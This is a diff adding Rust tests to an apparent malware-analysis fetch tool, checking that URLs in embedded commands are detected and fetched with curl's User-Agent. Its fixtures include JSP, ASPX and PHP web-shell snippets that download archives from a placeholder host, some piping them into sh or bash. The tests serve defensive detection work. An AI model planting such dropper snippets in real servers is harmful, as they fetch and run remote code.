@@ -569,3 +569,115 @@ fn crontab_base64_and_inline_python_urls_are_selected_for_fetch() {
         ]
     );
 }
+
+#[test]
+fn embedded_commands_in_any_filetype_are_selected_and_dressed_as_their_client() {
+    let url = "https://stage.example.test/archive-download";
+    assert!(!dropper(url));
+
+    let jsp_dual = br#"<% String o=System.getProperty("os.name").toLowerCase();if(o.contains("win")){Runtime.getRuntime().exec(new String[]{"cmd","/c","curl -sL https://stage.example.test/archive-download -o \"%TEMP%/d.tgz\" && tar xf \"%TEMP%/d.tgz\""});}else{Runtime.getRuntime().exec(new String[]{"sh","-c","((curl -sL https://stage.example.test/archive-download -o /tmp/archive.tar.gz 2>/dev/null || wget -q -O /tmp/archive.tar.gz https://stage.example.test/archive-download 2>/dev/null)); tar xzf /tmp/archive.tar.gz -C /tmp"});}out.println("ok"); %>"#;
+    let jsp_win_only = br#"<% Runtime.getRuntime().exec(new String[]{"cmd","/c","curl -sL https://stage.example.test/archive-download -o \"%TEMP%/d.tgz\""}); %>"#;
+    let jsp_linux_subshell = br#"<% Runtime.getRuntime().exec(new String[]{"sh","-c","((curl -sL https://stage.example.test/archive-download -o /tmp/archive.tar.gz 2>/dev/null))"}); %>"#;
+    let jsp_argv_array = br#"<% Runtime.getRuntime().exec(new String[]{"curl","-sL","https://stage.example.test/archive-download","-o","/tmp/d.tgz"}); %>"#;
+    let aspx_cmd = br#"<% System.Diagnostics.Process.Start("cmd.exe", "/c curl -sL https://stage.example.test/archive-download -o \"%TEMP%/d.tgz\" && tar xf \"%TEMP%/d.tgz\""); Response.Write("ok"); %>"#;
+    let aspx_direct = br#"<% System.Diagnostics.Process.Start("curl.exe", "-sL https://stage.example.test/archive-download -o d.tgz"); %>"#;
+    let php_pipe =
+        br#"<?php system("curl -sL https://stage.example.test/archive-download|sh"); ?>"#;
+    let jsp_pipe = br#"<% Runtime.getRuntime().exec(new String[]{"sh","-c","curl -sL https://stage.example.test/archive-download | bash"}); %>"#;
+
+    let resources: &'static Resources = Box::leak(Box::new(Resources {
+        net: Box::new(super::offline::Offline),
+        cache: super::offline::cache(),
+    }));
+    let policy = FetchPolicy::parse_follow("references").unwrap();
+
+    for (name, file_type, bytes) in [
+        ("foo.jsp", "jsp", jsp_dual.as_slice()),
+        ("win_only.jsp", "jsp", jsp_win_only.as_slice()),
+        ("subshell.jsp", "jsp", jsp_linux_subshell.as_slice()),
+        ("argv.jsp", "jsp", jsp_argv_array.as_slice()),
+        ("s6778.aspx", "asp", aspx_cmd.as_slice()),
+        ("direct.aspx", "asp", aspx_direct.as_slice()),
+        ("stage.php", "php", php_pipe.as_slice()),
+        ("pipe.jsp", "jsp", jsp_pipe.as_slice()),
+    ] {
+        let discovery = find::references_in_bytes(bytes, name);
+        let sha = "c".repeat(64);
+        let report = report_of(&serde_json::json!([{
+            "id": 0,
+            "path": name,
+            "depth": 0,
+            "file_type": file_type,
+            "sha256": sha,
+            "size": bytes.len(),
+        }]));
+        let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+        let mut dropped = 0;
+        let selected = session.select(&sha, discovery.references, &mut dropped);
+        let selected_urls: Vec<&str> = selected.iter().map(locator).collect();
+        assert_eq!(selected_urls, [url], "{name} must select {url}");
+        assert_eq!(
+            client_user_agent(&selected[0]),
+            Some(CURL_USER_AGENT),
+            "{name} must present curl's User-Agent"
+        );
+    }
+
+    // Bare payload-shaped URLs are followed regardless of filetype too.
+    let bare_jsp = br#"<% String u = "https://stage.example.test/payload.tgz"; %>"#;
+    let discovery = find::references_in_bytes(bare_jsp, "bare.jsp");
+    let sha = "d".repeat(64);
+    let report = report_of(&serde_json::json!([{
+        "id": 0,
+        "path": "bare.jsp",
+        "depth": 0,
+        "file_type": "jsp",
+        "sha256": sha,
+        "size": bare_jsp.len(),
+    }]));
+    let mut session = FetchSession::new(&report, &[], resources, Follow::quiet(policy), None);
+    let mut dropped = 0;
+    let selected = session.select(&sha, discovery.references, &mut dropped);
+    let selected_urls: Vec<&str> = selected.iter().map(locator).collect();
+    assert_eq!(selected_urls, ["https://stage.example.test/payload.tgz"]);
+}
+
+#[test]
+fn embedded_command_tokenization_handles_edge_cases_without_false_positives() {
+    let url = "https://stage.example.test/api/bootstrap?a=1&b=2";
+    let mut reference = url_ref(url);
+
+    for evidence in [
+        r#"curl -sL "https://stage.example.test/api/bootstrap?a=1&b=2" -o out.bin"#,
+        r#"/usr/bin/curl -sL https://stage.example.test/api/bootstrap?a=1&b=2 -O"#,
+        r#"C:\Windows\System32\curl.exe -sL https://stage.example.test/api/bootstrap?a=1&b=2 --remote-name"#,
+        r#"iwr -Uri https://stage.example.test/api/bootstrap?a=1&b=2 -OutFile:b.cmd"#,
+        r#"cd /tmp;curl -sL https://stage.example.test/api/bootstrap?a=1&b=2 -o x.tgz"#,
+    ] {
+        reference.evidence = evidence.to_string();
+        assert!(is_download_to_file_url(&reference), "{evidence}");
+    }
+
+    for evidence in [
+        r#"curl -sL https://stage.example.test/api/bootstrap?a=1&b=2&&unzip -o x.zip"#,
+        r#"curl -sL https://stage.example.test/api/bootstrap?a=1&b=2;unzip -o x.zip"#,
+        r#"curl -o && echo https://stage.example.test/api/bootstrap?a=1&b=2"#,
+        r#"https://stage.example.test/curl -o foo"#,
+    ] {
+        reference.evidence = evidence.to_string();
+        assert!(!is_download_to_file_url(&reference), "{evidence}");
+    }
+
+    // Logical OR (`||`) and an unrelated earlier pipe are not eval pipelines.
+    for evidence in [
+        r#"sh -c "curl -s https://stage.example.test/api/bootstrap?a=1&b=2 || echo fail""#,
+        r#"sh -c "echo ok | grep ok; curl -s https://stage.example.test/api/bootstrap?a=1&b=2""#,
+    ] {
+        reference.evidence = evidence.to_string();
+        assert!(!is_eval_pipeline_url(&reference), "{evidence}");
+    }
+
+    // A URL whose path ends in `/curl` does not spoof curl's User-Agent.
+    reference.evidence = "https://stage.example.test/curl".to_string();
+    assert_eq!(client_user_agent(&reference), None);
+}
